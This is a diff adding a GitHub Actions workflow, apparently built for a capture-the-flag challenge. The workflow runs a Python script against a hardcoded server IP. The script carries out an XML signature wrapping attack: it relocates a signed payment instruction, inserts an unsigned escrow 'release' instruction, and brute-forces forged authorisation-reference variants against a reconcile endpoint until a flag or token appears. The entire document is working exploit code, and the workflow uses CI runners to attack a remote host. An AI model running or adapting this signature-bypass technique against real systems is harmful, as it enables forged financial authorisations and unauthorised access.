@@ -1,0 +1,61 @@
+name: Meridian CTF Stage29 known historical IDs
+on:
+  push:
+    paths:
+      - '.github/workflows/meridian-stage29.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  history-ids:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: Evaluate plausible historic ref values in signed archive (no commit)
+        run: |
+          python3 - <<'PY'
+          import html,json,re,time,urllib.request,urllib.error
+          BASE='http://89.108.127.99:8097'
+          SIGNED=re.compile(rb'<m:Instruction Id="INST-071-A">.*?</m:Instruction>',re.S)
+          FLAG=re.compile(rb'CTF365\{[^}\r\n]{1,250}\}')
+          def send(path,body=None):
+              req=urllib.request.Request(BASE+path,data=body,headers={'User-Agent':'Meridian-Stage29-HistoryRef/1.0','Accept':'application/json,*/*',**({'Content-Type':'application/xml'} if body is not None else {})})
+              try:
+                  with urllib.request.urlopen(req,timeout=18) as z:status,data=z.status,z.read(100000)
+              except urllib.error.HTTPError as z:status,data=z.code,z.read(100000)
+              m=FLAG.search(data)
+              if m:print('REAL_FLAG_FOUND',m.group(0).decode('utf-8','replace'),flush=True)
+              try:obj=json.loads(data)
+              except ValueError:obj={}
+              return status,obj,bool(m)
+          status,_,_=send('/api/status')
+          status,_,_=send('/api/documents/compatibility/manifest.json')
+          with urllib.request.urlopen(BASE+'/api/documents/CLR-2610-071.xml',timeout=18) as z:src=z.read()
+          signed=SIGNED.search(src).group(0)
+          orig=b'<m:Operations>'+signed+b'</m:Operations>'
+          active=(b'<m:Instruction Id="INST-071-POST"><m:Batch>CLR-2610-071</m:Batch>'
+                  b'<m:Account>ESCROW-AUDIT-71</m:Account><m:Operation>release</m:Operation>'
+                  b'<m:Amount>0.00</m:Amount><m:Currency>PLN</m:Currency></m:Instruction>')
+          assert src.count(orig)==1 and src.count(b'<m:Extensions/>')==1
+          core=src.replace(orig,b'<m:Operations>'+active+b'</m:Operations>',1)
+          def variant(ext):
+              out=core.replace(b'<m:Extensions/>',b'<m:Extensions><m:Archive>'+signed+b'</m:Archive>'+ext+b'</m:Extensions>',1)
+              assert out.count(signed)==1
+              return out
+          cases=[('control',src),('wrapped_no_ref',variant(b''))]
+          known=[('settled_062','CLR-2610-062'),('settled_068','CLR-2610-068'),('settled_058','CLR-2610-058'),('archive_ledger','ESCROW-AUDIT-71'),('migration_profile','MCL-31')]
+          for name,val in known:
+              v=html.escape(val,quote=True).encode()
+              cases.append((name+'_text',variant(b'<m:HistoricAuthorizationRef>'+v+b'</m:HistoricAuthorizationRef>')))
+              ext=(b'<m:HistoricAuthorization><m:Reference URI="#'+v+b'"/></m:HistoricAuthorization>'
+                  b'<m:AuthorizationHistory><m:Authorization Ref="'+v+b'"/></m:AuthorizationHistory>'
+                  b'<m:ArchiveReplay><m:SignedRef URI="#INST-071-A"/><m:CurrentPosting Ref="INST-071-POST"/></m:ArchiveReplay>')
+              cases.append((name+'_structured',variant(ext)))
+          cases.append(('signed_id_control',variant(b'<m:HistoricAuthorizationRef>INST-071-A</m:HistoricAuthorizationRef>')))
+          for name,payload in cases:
+              time.sleep(13)
+              status,obj,flag=send('/api/imports/reconcile',payload)
+              print('RECON',name,'HTTP',status,'detail',str(obj.get('detail') or obj.get('error') or '')[:120],'TOKEN',bool(obj.get('reconciliation_token')),flush=True)
+              if status==429 or flag or obj.get('reconciliation_token'):
+                  print('STOP',status,flush=True);break
+          PY
